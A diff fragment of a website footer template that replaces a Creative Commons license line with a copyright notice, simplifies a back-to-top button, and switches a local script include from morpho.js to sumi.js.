-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
+    <p>&copy; 2023–2027 serioton</p>
+    
   </div>
 </footer>
-<button class="to-top" type="button" data-to-top aria-label="Back to top">
-  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
-  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
-</button>
+<button class="to-top" type="button" data-to-top aria-label="Back to top"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg></button>
 
   <div class="search" data-search hidden
      data-index="/search.json"
@@ -353,7 +425,7 @@
 </div>
 
   
-<script src="/js/morpho.js" defer></script>
+<script src="/js/sumi.js" defer></script>
 
 
 
